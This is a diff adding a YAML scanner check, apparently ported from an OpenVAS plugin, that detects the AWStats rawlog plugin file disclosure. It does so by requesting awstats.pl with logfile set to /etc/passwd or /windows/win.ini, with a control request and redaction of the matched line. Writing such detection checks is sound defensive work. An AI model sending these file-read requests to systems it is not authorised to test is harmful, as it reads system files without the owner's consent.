@@ -1,0 +1,179 @@
+# AWStats rawlog plugin logfile parameter file disclosure
+#
+# With the rawlog plugin enabled, awstats.pl (before 6.2) opens the file named by the logfile parameter and prints its lines, so an absolute path returns any file the web server user can read.
+#
+# Detection (benign, read-only, QoD 75): GET /awstats.pl?logfile=/etc/passwd under /cgi-bin, then /awstats, then /cgi-bin/awstats, then the web root;
+# the page must answer 200 and carry the content of /etc/passwd; when it does not, windows/win.ini is tried.
+# A control request (same parameter, a path in an absent random directory that still ends with the file that hit)
+# must come back WITHOUT any of these files, so a blanket responder or a honeypot keying a fake file on the file
+# name is not reported (fail-closed: no control reply, no finding). The account name (unless root), password
+# field and gecos of the uid-0 line are redacted before they reach the finding.
+#
+# Ported from OpenVAS/Greenbone NVT pre2008/awstats_input_vuln.nasl (GPL-2.0-only).
+uid: 13c69475-d857-4eb6-a391-4926eaccbaca
+name: "AWStats rawlog plugin logfile parameter file disclosure"
+description: |
+  Tests AWStats with the rawlog plugin enabled (version 6.1 and earlier) for the file disclosure through the logfile parameter of awstats.pl, which prints the lines of the file it names.
+
+  The feed requests /awstats.pl under /cgi-bin, then /awstats, then /cgi-bin/awstats, then the web root with logfile set to /etc/passwd and, when no passwd content comes back, /windows/win.ini. The content of the file in the reply confirms
+  the read. A control request for an absent random file through the same parameter must not return any of these files, so a server that serves the same
+  content on every request is not reported. Only world-readable system files are read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [awstats, php, file-read, local-file-inclusion, web-application]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.awstats.org/"
+  # OpenVAS/Greenbone NASL pre2008/awstats_input_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/cgi-bin", "/awstats", "/cgi-bin/awstats", ""]
+
+  - id: init-lin-proof
+    action: set_var
+    var_name: lin_proof
+    var_value: ""
+
+  - id: init-win-file
+    action: set_var
+    var_name: win_file
+    var_value: ""
+
+  - id: init-winini-r
+    action: set_var
+    var_name: winini_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-path
+    action: set_var
+    var_name: ctrl_path
+    var_value: ""
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: read-passwd
+    action: http_request
+    method: GET
+    path: "{{dir}}/awstats.pl?logfile=/etc/passwd&filterrawlog=&rawlog_maxlines=5000&config={{target_host}}&framename=main&pluginmode=rawlog"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: passwd_r
+
+  # No on_match: the raw body must not become evidence.
+  - id: passwd-content
+    action: match
+    source: passwd_r.body
+    pattern: "(?m)(?:^|>)([^:\\r\\n<>]+):[^:\\r\\n]*:0:([0-9]+):[^:\\r\\n]*:([^:\\r\\n]*:[^:\\r\\n<]*)"
+    condition: "passwd_r.status == 200"
+    store_as: passwd_m
+
+  - id: passwd-redact
+    action: script
+    code: |
+      if passwd_r.status == 200 && passwd_m.matched && passwd_m.captures.len() > 2 {
+        if passwd_m.captures[0] == "root" {
+          "root:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:" + passwd_m.captures[2]
+        } else {
+          "<redacted>:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:<redacted>"
+        }
+      } else { "" }
+    store_as: lin_proof
+
+  - id: read-winini
+    action: http_request
+    method: GET
+    path: "{{dir}}/awstats.pl?logfile=/windows/win.ini&filterrawlog=&rawlog_maxlines=5000&config={{target_host}}&framename=main&pluginmode=rawlog"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof == "" && passwd_r.status != 0'
+    store_as: winini_r
+
+  - id: winini-content
+    action: match
+    source: winini_r.body
+    pattern: "(?i)(; for 16-bit app support|\\[fonts\\])"
+    condition: 'lin_proof == "" && winini_r.status == 200'
+    on_match:
+      set_vars:
+        win_file: "windows/win.ini"
+
+  # Control: the absent path sits in a random missing directory but still ENDS with the file that hit.
+  - id: control-path
+    action: script
+    code: |
+      let f = if lin_proof != "" { "etc/passwd" } else { win_file };
+      "noctis-absent-" + oob_token + "/" + f
+    condition: 'lin_proof != "" || win_file != ""'
+    store_as: ctrl_path
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{dir}}/awstats.pl?logfile=/{{ctrl_path}}&filterrawlog=&rawlog_maxlines=5000&config={{target_host}}&framename=main&pluginmode=rawlog"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof != "" || win_file != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?mi)((?:^|>)[^:\\r\\n<>]+:[^:\\r\\n]*:0:[0-9]+:|; for 16-bit app support|\\[fonts\\])"
+    condition: 'lin_proof != "" || win_file != ""'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  - id: report-passwd
+    action: match
+    source: lin_proof
+    pattern: "^(?:root|<redacted>):<redacted>:0:[0-9]+:"
+    condition: "ctrl_r.status != 0 && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "AWStats rawlog plugin logfile parameter file disclosure"
+        description: "A request to /awstats.pl with logfile set to /etc/passwd returned the content of /etc/passwd, while the same request for an absent file did not. The same flaw reads any other file the web server user can read."
+        remediation: "Update AWStats to a version without the rawlog plugin flaw, or disable the rawlog plugin."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/awstats.pl?logfile=/etc/passwd returned /etc/passwd; control for an absent file returned no file content ({{lin_proof}})"
+      stop: true
+
+  - id: report-windows
+    action: match
+    source: win_file
+    pattern: "^windows/win\\.ini$"
+    condition: "ctrl_r.status != 0 && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "AWStats rawlog plugin logfile parameter file disclosure"
+        description: "A request to /awstats.pl with logfile set to /windows/win.ini returned that file's content, while the same request for an absent file did not. The same flaw reads any other file the web server user can read."
+        remediation: "Update AWStats to a version without the rawlog plugin flaw, or disable the rawlog plugin."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/awstats.pl?logfile=/{{win_file}} returned the content of {{win_file}}; control for an absent file returned no file content"
+      stop: true
